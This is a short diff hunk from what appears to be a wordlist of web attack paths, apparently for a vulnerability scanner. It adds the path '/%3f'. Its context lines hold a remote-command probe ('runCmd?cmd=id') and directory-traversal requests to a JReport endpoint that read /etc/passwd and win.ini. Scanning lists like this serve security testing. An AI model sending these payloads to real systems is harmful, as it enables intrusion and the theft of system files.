@@ -225,3 +225,4 @@
 /AdminPage/conf/runCmd?cmd=id
 /jreport/sendfile/help/../../../../../../../../../../../../../../etc/passwd
 /jreport/sendfile/help/../../../../../../../../../../../../../../Windows/win.ini
+/%3f
